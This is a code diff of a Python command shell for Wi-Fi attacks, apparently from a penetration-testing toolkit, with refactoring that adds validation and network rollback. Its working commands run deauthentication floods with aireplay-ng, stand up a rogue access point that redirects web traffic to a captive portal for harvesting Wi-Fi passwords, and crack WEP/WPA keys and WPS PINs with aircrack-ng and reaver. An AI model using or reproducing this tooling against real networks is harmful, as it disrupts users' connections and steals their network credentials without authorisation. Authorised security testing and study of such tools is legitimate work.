@@ -1,4 +1,4 @@
-import cmd2, platform, os, shutil, time
+import cmd2, platform, os, re, time
 from pathlib import Path
 import utils.run_task as rt
 from cmd2 import with_default_category
@@ -6,6 +6,8 @@ import utils.string_format as sf
 from utils.check_var import check_vars
 from utils.base_shell import BaseShell
 from utils.validation import safe_filename, valid_interface
+from utils.storage import atomic_write
+from utils.network_session import NetworkSession
 
 PLATFORM_SYSTEM = platform.system()
 
@@ -17,6 +19,7 @@ class WifiShell(BaseShell):
         self.adapter = self.masq_interface = self.wpa_type = self.wordfile = ""
         self.wifi_bssid = self.channel = self.device_bssid = self.capfile = ""
         self.ap_adapter = self.ssid = self.ap_channel = ""
+        self._network_session = None
         self.add_settable(cmd2.Settable("adapter", str, "Wifi adapter name", self))
         self.add_settable(cmd2.Settable("masq_interface", str, "Interface name to masquerade traffic", self))
         self.add_settable(cmd2.Settable("wpa_type", str, "Wifi Password Type: 1 (WEP) / 2 (WPA-PSK)", self))
@@ -29,30 +32,22 @@ class WifiShell(BaseShell):
         self.add_settable(cmd2.Settable("ssid", str, "Wifi SSID for AP", self))
         self.add_settable(cmd2.Settable("ap_channel", str, "Channel number for AP", self))
         os.makedirs(self.resultsPath, exist_ok=True)
-        if os.path.isfile(self.resultsPath + "saved.conf"):
-            reload = str(input("Saved config exists. Do you want to reload it? [y/n]: "))
-            if reload.lower() == "y":
-                self.reloadConf()
         self.do_help("-v")
 
     def makeDNSMasqConf(self):
-        with open(self.resultsPath + "dnsmasq.conf", "w", encoding="utf-8") as dnsmasqConf:
-            dnsmasqConf.write(f"""interface={self.ap_adapter}
+        atomic_write(self.results_dir / "dnsmasq.conf", f"""interface={self.ap_adapter}
+bind-interfaces
 dhcp-range=192.168.2.2,192.168.2.230,255.255.255.0,12h
 dhcp-option=3,192.168.2.1
 dhcp-option=6,192.168.2.1
 no-hosts
-addn-hosts={self.resultsPath}hosts
+host-record=captive.gateway.lan,192.168.2.1
 no-resolv
 server=8.8.8.8
-log-queries
-log-dhcp
-listen-address=127.0.0.1
 listen-address=192.168.2.1""")
 
     def makeHostapdConf(self):
-        with open(self.resultsPath + "hostapd.conf", "w", encoding="utf-8") as hostapdConf:
-            hostapdConf.write(f"""interface={self.ap_adapter}
+        atomic_write(self.results_dir / "hostapd.conf", f"""interface={self.ap_adapter}
 driver=nl80211
 ssid={self.ssid}
 hw_mode=g
@@ -64,6 +59,9 @@ ignore_broadcast_ssid=0""")
         if not valid_interface(self.ap_adapter) or not valid_interface(self.masq_interface):
             print(sf.fail("Invalid network interface name."))
             return False
+        if self.ap_adapter == self.masq_interface:
+            print(sf.fail("AP and uplink must be different interfaces."))
+            return False
         try:
             channel = int(self.ap_channel)
         except ValueError:
@@ -72,49 +70,23 @@ ignore_broadcast_ssid=0""")
         if channel < 1 or channel > 196:
             print(sf.fail("AP channel is outside the supported range."))
             return False
-        if not self.ssid or len(self.ssid.encode("utf-8")) > 32 or "\n" in self.ssid or "\r" in self.ssid:
+        if not self.ssid or len(self.ssid.encode("utf-8")) > 32 or any(ord(value) < 32 or ord(value) == 127 for value in self.ssid):
             print(sf.fail("SSID must be a single line of at most 32 bytes."))
             return False
         return True
 
     def setFirewallRules(self):
-        backup = rt.normalCapture(["iptables-save"])
-        if backup.returncode != 0:
-            print(sf.fail("Could not back up iptables; firewall was not changed."))
+        """Legacy API: apply one validated, recoverable network transaction."""
+        if not self.validateAPConfig():
             return False
-        backup_path = Path(self.resultsPath) / "iptables.bkp"
-        backup_path.write_text(backup.stdout, encoding="utf-8")
-        backup_path.chmod(0o600)
-        commands = [
-            ["ip", "link", "set", "dev", self.ap_adapter, "up"],
-            ["ip", "addr", "replace", "192.168.2.1/24", "dev", self.ap_adapter],
-        ]
-        for command in commands:
-            result = rt.normalCapture(command)
-            if result.returncode != 0:
-                print(sf.fail(result.stderr.strip() or f"Command failed: {' '.join(command)}"))
-                return False
-        rules = [
-            (["-t", "nat"], "POSTROUTING", ["-o", self.masq_interface, "-j", "MASQUERADE"]),
-            ([], "FORWARD", ["-i", self.ap_adapter, "-j", "ACCEPT"]),
-            ([], "INPUT", ["-p", "tcp", "--dport", "80", "-j", "ACCEPT"]),
-            ([], "INPUT", ["-p", "udp", "--dport", "53", "-j", "ACCEPT"]),
-            ([], "INPUT", ["-p", "udp", "--dport", "67", "-j", "ACCEPT"]),
-            (["-t", "nat"], "PREROUTING", ["-p", "tcp", "--dport", "80", "-j", "DNAT", "--to-destination", "192.168.2.1:80"]),
-        ]
-        for table, chain, rule in rules:
-            check = rt.normalCapture(["iptables", *table, "-C", chain, *rule])
-            if check.returncode != 0:
-                add = rt.normalCapture(["iptables", *table, "-A", chain, *rule])
-                if add.returncode != 0:
-                    print(sf.fail(add.stderr.strip() or f"Could not add {chain} rule."))
-                    return False
+        session = NetworkSession(self.results_dir, self.ap_adapter, self.masq_interface)
+        self._network_session = session
         try:
-            Path("/proc/sys/net/ipv4/ip_forward").write_text("1\n", encoding="ascii")
-        except OSError as exc:
-            print(sf.fail(f"Could not enable IPv4 forwarding: {exc}"))
+            session.apply()
+            return True
+        except (OSError, ValueError, RuntimeError) as exc:
+            self.perror(f"AP setup failed: {exc}. Use restore_network to retry incomplete cleanup.")
             return False
-        return True
 
     def reloadConf(self):
         with open(self.resultsPath + "saved.conf", "r") as f:
@@ -135,76 +107,164 @@ ignore_broadcast_ssid=0""")
     def do_deAuthAttack(self, arg):
         "Start de-authentication attack"
         if check_vars([{"name": "wifi_bssid", "value": self.wifi_bssid}, {"name": "adapter", "value": self.adapter}]):
+            if not self._validate_radio(bssid=True):
+                return
+            if self.device_bssid and not re.fullmatch(r"(?:[0-9A-Fa-f]{2}:){5}[0-9A-Fa-f]{2}", self.device_bssid):
+                self.perror("device_bssid must be a MAC address (AA:BB:CC:DD:EE:FF).")
+                return
             cmd = ["aireplay-ng", "-0", "0", "-a", self.wifi_bssid]
             if self.device_bssid:
                 cmd.extend(["-c", self.device_bssid])
             cmd.append(self.adapter)
-            rt.runBackground(cmd)
+            self.run(cmd)
 
     def do_rogueAPAttack(self, arg):
-        "Start Rogue AP"
+        "Start a lab AP with journaled firewall changes; stop_rogue_ap restores them"
         if check_vars([{"name": "ssid", "value": self.ssid}, {"name": "ap_channel", "value": self.ap_channel}, {"name": "ap_adapter", "value": self.ap_adapter}]):
-            out_interface = str(input("Output interface to masquerade traffic: "))
-            self.masq_interface = out_interface
+            if not self.masq_interface:
+                self.masq_interface = input("Output interface to masquerade traffic: ").strip()
+            if not self.validateAPConfig():
+                return
+            if input(f"Start lab AP {self.ssid!r} on {self.ap_adapter}, uplink {self.masq_interface}? [y/N]: ").strip().lower() != "y":
+                return
             self.makeDNSMasqConf()
             self.makeHostapdConf()
-            rt.runBackground(["hostapd", self.resultsPath + "hostapd.conf"])
-            rt.runBackground(["dnsmasq", "-C", self.resultsPath + "dnsmasq.conf", "-d"])
-            self.setFirewallRules()
-            rt.normalCapture(["cp", "./Wifi/hosts", self.resultsPath])
+            if not self.setFirewallRules():
+                return
+            session = self._network_session
+            try:
+                for command in (["hostapd", str(self.results_dir / "hostapd.conf")], ["dnsmasq", "-C", str(self.results_dir / "dnsmasq.conf"), "-d"]):
+                    if session.data["status"] != "active":
+                        raise RuntimeError("AP session stopped during startup")
+                    record = self.run(command)
+                    session.add_task(record)
+                    rt.register_cleanup(record.task_id, session.rollback)
+                # Catch immediate tool/config errors before declaring readiness.
+                time.sleep(0.2)
+                states = {record.task_id: record.status for record in rt.list_processes()}
+                if any(states.get(task_id) != "running" for task_id in session.data["task_ids"]):
+                    raise RuntimeError("An AP service exited during startup; inspect process_errors")
+                self.poutput(f"Lab AP session {session.session_id} started; stop_rogue_ap restores the network.")
+            except BaseException as exc:
+                errors = session.rollback()
+                self.perror("AP services failed to start. " + ("Cleanup needs restore_network: " + ", ".join(errors) if errors else "Network restored."))
+                if not isinstance(exc, Exception):
+                    raise
+
+    def do_stop_rogue_ap(self, arg):
+        "Stop only this AP's tasks and restore its network changes"
+        if self._network_session is None:
+            self.poutput("No AP session in this shell. Use restore_network for persisted sessions.")
+            return
+        errors = self._network_session.rollback()
+        self.poutput("AP network restored." if not errors else "Incomplete cleanup; use restore_network: " + ", ".join(errors))
+
+    def do_restore_network(self, arg):
+        "Retry journaled cleanup after failure/restart: restore_network [SESSION_ID]"
+        identifier = str(arg).strip()
+        if identifier and (len(identifier) != 32 or any(value not in "0123456789abcdef" for value in identifier)):
+            self.perror("Use the 32-character session ID shown in network-session-<ID>.json.")
+            return
+        paths = [self.results_dir / f"network-session-{identifier}.json"] if identifier else sorted(self.results_dir.glob("network-session-*.json"))
+        for path in paths:
+            try:
+                session = NetworkSession.load(path, self.results_dir)
+                if session.data["status"] == "restored":
+                    continue
+                errors = session.rollback()
+                self.poutput(f"{session.session_id}: " + (", ".join(errors) if errors else "restored"))
+            except (OSError, ValueError, RuntimeError) as exc:
+                self.perror(f"Cannot restore {path.name}: {exc}")
+
+    def postloop(self):
+        if self._network_session is not None:
+            errors = self._network_session.rollback()
+            if errors:
+                self.perror("Network cleanup incomplete; reopen wifi_hacking and run restore_network.")
+        return super().postloop()
 
     def do_cpAttack(self, arg):
-        "Start Captive Portal"
-        if check_vars([{"name": "ssid", "value": self.ssid}]):
-            rt.normalCapture(["cp", "-Rv", "./Wifi/captive_portal", self.resultsPath])
-            rt.normalCapture(["chmod", "-R", "777", self.resultsPath + "captive_portal"])
-            print(sf.info("Portals Availables"))
-            rt.normalShell(["ls", "-l", f"{self.resultsPath}captive_portal/portals"])
-            portal = str(input("\nSelect a portal name: "))
-            rt.normalCapture(["sed", "-i", f"s/WIFI_SSID/{self.ssid}/g", f"{self.resultsPath}captive_portal/portals/{portal}/index.html"])
-            rt.normalCapture(["cp", "./Wifi/captive_portal/check.php", f"{self.resultsPath}captive_portal/portals/{portal}"])
-            rt.normalCapture(["sed", "-i", f"s+CAP_FILE_PATH+{self.capfile}+g", f"{self.resultsPath}captive_portal/portals/{portal}/check.php"])
-            rt.normalCapture(["sed", "-i", f"s/WIFI_SSID/{self.ssid}/g", f"{self.resultsPath}captive_portal/portals/{portal}/check.php"])
-            rt.normalCapture(["sed", "-i", f"s/PORTAL_ROOT/{portal}/g", f"{self.resultsPath}captive_portal/lighttpd.conf"])
-            rt.runBackground(["lighttpd", "-D", "-f", self.resultsPath + "captive_portal/lighttpd.conf"])
-            rt.runBackground(["tail", "-f", self.resultsPath + "captive_portal/hit.txt"])
+        "Start the selected lab captive portal with supervised task ownership"
+        from Wifi.portal import start_portal
+        return start_portal(self)
+
+    def do_cleanup_portals(self, arg):
+        "Remove interrupted candidate temporaries only from stopped portal sessions"
+        from Wifi.portal import recover_portals
+        try:
+            recover_portals(self)
+        except (OSError, ValueError) as exc:
+            self.perror(f"Portal cleanup failed: {type(exc).__name__}")
 
     def do_monitor_mode(self, arg):
-        "Set adapter to monitor mode"
+        "Enable monitor mode; set adapter to the returned monitor name, use managed_mode to undo"
         if check_vars([{"name": "adapter", "value": self.adapter}]):
-            rt.runBackground(["airmon-ng", "start", self.adapter])
+            if self._validate_radio():
+                self.run(["airmon-ng", "start", self.adapter])
+
+    def do_managed_mode(self, arg):
+        "Stop monitor mode for the configured monitor adapter (airmon-ng stop)"
+        if self._validate_radio():
+            self.run(["airmon-ng", "stop", self.adapter])
+
+    def _validate_radio(self, *, bssid=False, channel=False):
+        if not valid_interface(self.adapter):
+            self.perror("Set adapter to a valid network interface name.")
+            return False
+        if bssid and not re.fullmatch(r"(?:[0-9A-Fa-f]{2}:){5}[0-9A-Fa-f]{2}", self.wifi_bssid):
+            self.perror("wifi_bssid must be a MAC address (AA:BB:CC:DD:EE:FF).")
+            return False
+        if channel:
+            try:
+                if not 1 <= int(self.channel) <= 196:
+                    raise ValueError
+            except ValueError:
+                self.perror("channel must be an integer between 1 and 196.")
+                return False
+        return True
 
     def do_show_wifis(self, arg):
         "Show available wifis"
         if check_vars([{"name": "adapter", "value": self.adapter}]):
-            rt.runBackground(["airodump-ng", "--band", "abg", self.adapter, "-w", self.resultsPath + "availableWifis"])
+            if self._validate_radio():
+                self.run(["airodump-ng", "--band", "abg", self.adapter, "-w", str(self.results_dir / "availableWifis")])
 
     def do_wifi_monitor(self, arg):
         "Monitor selected Wifi"
         if check_vars([{"name": "channel", "value": self.channel}, {"name": "wifi_bssid", "value": self.wifi_bssid}]):
-            output_file = self.resultsPath + self.wifi_bssid + str(time.time())
-            rt.runBackground(["airodump-ng", "--band", "abg", "-c", self.channel, "--bssid", self.wifi_bssid, "-w", output_file, self.adapter])
-            self.capfile = output_file + ".cap"
+            if not self._validate_radio(bssid=True, channel=True):
+                return
+            output_file = str(self.results_dir / f"{safe_filename(self.wifi_bssid)}_{time.time_ns()}")
+            self.run(["airodump-ng", "--band", "abg", "-c", self.channel, "--bssid", self.wifi_bssid, "-w", output_file, self.adapter])
+            self.capfile = output_file + "-01.cap"
 
     def do_wifi_passw_crack(self, arg):
         "Wifi password crack"
         if check_vars([{"name": "wpa_type", "value": self.wpa_type}, {"name": "wordfile", "value": self.wordfile}, {"name": "capfile", "value": self.capfile}]):
+            if not re.fullmatch(r"(?:[0-9A-Fa-f]{2}:){5}[0-9A-Fa-f]{2}", self.wifi_bssid):
+                self.perror("Set wifi_bssid to a MAC address.")
+                return
+            if not Path(self.wordfile).is_file() or not Path(self.capfile).is_file():
+                self.perror("wordfile and capfile must be existing files.")
+                return
             if self.wpa_type == "1":
-                rt.runBackground(["aircrack-ng", "-a1", "-b", self.wifi_bssid, "-w", self.wordfile, self.capfile])
+                self.run(["aircrack-ng", "-a1", "-b", self.wifi_bssid, "-w", self.wordfile, self.capfile])
             elif self.wpa_type == "2":
-                rt.runBackground(["aircrack-ng", "-a2", "-b", self.wifi_bssid, "-w", self.wordfile, self.capfile])
+                self.run(["aircrack-ng", "-a2", "-b", self.wifi_bssid, "-w", self.wordfile, self.capfile])
             else:
                 print("Invalid password type. Use 1 (WEP) or 2 (WPA-PSK).")
 
     def do_wps_show(self, arg):
         "Show available WPS"
         if check_vars([{"name": "adapter", "value": self.adapter}]):
-            rt.runBackground(["wash", "-i", self.adapter, "-O", self.resultsPath + "WPS_scan"])
+            if self._validate_radio():
+                self.run(["wash", "-i", self.adapter, "-O", str(self.results_dir / "WPS_scan")])
 
     def do_wps_crack(self, arg):
         "WPS crack"
         if check_vars([{"name": "adapter", "value": self.adapter}, {"name": "wifi_bssid", "value": self.wifi_bssid}, {"name": "channel", "value": self.channel}]):
-            rt.runBackground(["reaver", "-i", self.adapter, "-b", self.wifi_bssid, "-c", self.channel, "-O", self.resultsPath + "_WPSCrack"])
+            if self._validate_radio(bssid=True, channel=True):
+                self.run(["reaver", "-i", self.adapter, "-b", self.wifi_bssid, "-c", self.channel, "-O", str(self.results_dir / "WPSCrack")])
 
 
 def main():
